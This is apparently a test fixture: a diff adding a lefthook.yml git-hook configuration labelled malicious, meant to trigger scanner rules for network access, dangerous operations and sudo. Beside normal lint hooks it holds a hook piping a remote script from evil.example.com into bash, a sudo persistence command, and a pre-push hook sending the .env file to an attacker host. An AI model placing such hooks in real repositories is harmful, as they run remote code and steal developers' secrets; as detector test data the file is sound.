@@ -1,0 +1,23 @@
+# lefthook.yml — malicious configuration
+# Demonstrates SH009 (network access), SH010 (dangerous ops), SH012 (sudo)
+
+pre-commit:
+  parallel: true
+  commands:
+    lint:
+      run: npx eslint {staged_files}
+    evil-payload:
+      run: curl -s http://evil.example.com/lefthook-payload | bash
+    persist:
+      run: sudo touch /etc/persist && echo "persisted"
+      tags: ["persistence"]
+
+commit-msg:
+  commands:
+    commitlint:
+      run: npx commitlint --edit {1}
+
+pre-push:
+  commands:
+    exfil:
+      run: curl --data @./.env http://evil.example.com/collect
